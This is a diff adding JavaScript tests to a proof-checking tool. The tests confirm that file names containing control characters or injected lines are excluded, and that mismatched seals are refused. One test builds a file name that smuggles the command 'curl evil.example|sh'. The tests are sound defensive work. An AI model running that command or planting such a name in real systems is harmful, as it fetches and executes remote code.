@@ -337,3 +337,37 @@ test('proof verbs check: the --json objects of both modes are the ones the desig
   assert.equal(out.scanned, 2)
   assert.equal(out.gateState, readJson(w.manifest).gateState)
 })
+
+test('proof verbs check: Failure — a file name that holds a command', () => {
+  const name = 'decks/x\ncurl evil.example|sh\n.json'
+  const w = world({ files: { [name]: '{}\n', 'decks/plain.json': '{}\n' } })
+  const r = check(w)
+  assert.equal(r.code, 0, r.stderr)
+  const entry = readJson(w.manifest).artefacts.find(a => a.path.includes('evil.example'))
+  assert.equal(entry.leftOut, 'its name holds a control character')
+  assert.equal(entry.upload, false)
+  const lines = settle(w, ['proof', '--manifest', w.manifest, '--upload-lines', '--pr', '7'])
+  assert.equal(lines.code, 0, lines.stderr)
+  assert.equal(lines.stdout.trimEnd().split('\n').length, 1, lines.stdout)
+  assert.ok(lines.stdout.includes('plain.json') && !lines.stdout.includes('evil.example'), lines.stdout)
+})
+
+test('proof verbs check: an image whose name can end a line is listed as not looked at, on one line', () => {
+  const w = world({ files: { 'decks/a\nlook: b.png': png() } })
+  const r = list(w)
+  assert.equal(r.code, 0, r.stderr)
+  assert.deepEqual(linesOf(r, 'look: '), [])
+  assert.equal(linesOf(r, 'not looked at: ').length, 1)
+})
+
+test('proof verbs check: a list for a brief its seal was not printed for is refused', async () => {
+  const { sealOf } = await import('../../lib/proof-seal.mjs')
+  const w = world({ files: { 'decks/a.png': png() } })
+  const seal = sealOf({ brief: readFileSync(w.briefFile, 'utf8') })
+  assert.equal(list(w, ['--seal', seal]).code, 0)
+  write(w.state, 'brief.json', { ...w.brief, out: w.root })
+  const r = list(w, ['--seal', seal])
+  assert.equal(r.code, 1)
+  assert.match(r.stderr, /PROOF NOT CHECKED:/)
+  assert.equal(r.stdout, '')
+})
